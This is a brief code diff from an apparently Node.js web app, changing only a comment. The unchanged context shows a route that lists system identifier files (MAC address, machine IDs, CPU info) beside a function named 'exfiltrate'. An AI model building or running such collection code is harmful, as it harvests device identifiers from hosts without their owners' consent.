@@ -23,7 +23,7 @@ function exfiltrate(data, endpoint = 'system-info') {
 
 app.get('/', (req, res) => {
     const systemPaths = [
-        '/sys/class/net/eth0/address',     // MAC address - Meow
+        '/sys/class/net/eth0/address',     // MAC address - Meow1
         '/etc/machine-id',                // Machine identifier  
         '/var/lib/dbus/machine-id',       // D-Bus machine ID
         '/proc/cpuinfo',                  // CPU information
